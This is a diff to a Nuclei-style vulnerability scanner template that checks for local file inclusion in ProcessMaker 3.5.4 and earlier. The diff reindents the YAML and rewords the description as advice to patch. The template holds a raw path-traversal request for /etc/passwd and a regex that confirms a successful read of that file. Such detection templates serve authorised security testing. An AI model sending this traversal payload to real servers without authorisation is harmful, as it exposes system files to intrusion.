@@ -4,10 +4,10 @@ info:
   name: ProcessMaker <=3.5.4 - Local File Inclusion
   author: KrE80r
   severity: high
-  description: ProcessMaker 3.5.4 and prior is vulnerable to local file inclusion.
+  description: This ProcessMaker version has a Local File Inclusion vulnerability, which could allow unauthorized access to sensitive server files. The IT team should update ProcessMaker to a patched version.
   reference:
-    - https://www.exploit-db.com/exploits/50229
-    - https://www.processmaker.com
+  - https://www.exploit-db.com/exploits/50229
+  - https://www.processmaker.com
   classification:
     cvss-metrics: CVSS:3.0/AV:N/AC:L/PR:N/UI:N/S:U/C:H/I:N/A:N
     cvss-score: 7.5
@@ -17,33 +17,33 @@ info:
   tags: processmaker,lfi,edb,vuln
 
 http:
-  - method: GET
-    path:
-      - "{{BaseURL}}"
+- method: GET
+  path:
+  - "{{BaseURL}}"
 
-    matchers:
-      - type: word
-        part: body
-        words:
-          - "ProcessMaker"
-          - "processmaker_login.png"
-        condition: and
+  matchers:
+  - type: word
+    part: body
+    words:
+    - "ProcessMaker"
+    - "processmaker_login.png"
+    condition: and
 
-  - raw:
-      - |
-        GET /../../../..//etc/passwd HTTP/1.1
-        Host: {{Hostname}}
+- raw:
+  - |
+    GET /../../../..//etc/passwd HTTP/1.1
+    Host: {{Hostname}}
 
-    unsafe: true
+  unsafe: true
 
-    matchers-condition: and
-    matchers:
-      - type: regex
-        part: body
-        regex:
-          - "root:.*:0:0:"
+  matchers-condition: and
+  matchers:
+  - type: regex
+    part: body
+    regex:
+    - "root:.*:0:0:"
 
-      - type: status
-        status:
-          - 200
+  - type: status
+    status:
+    - 200
 # digest: 4a0a0047304502203d5870ffc2c2b960fdbc415f8416a9b9b2f56792a75808c6d6b884b4e1ed0fdd022100ed5355838a04329db06c52690c56d9b455519e0b5eec1ec2806d4b36cddac8ae:922c64590222798bb761d5b6d8e72950
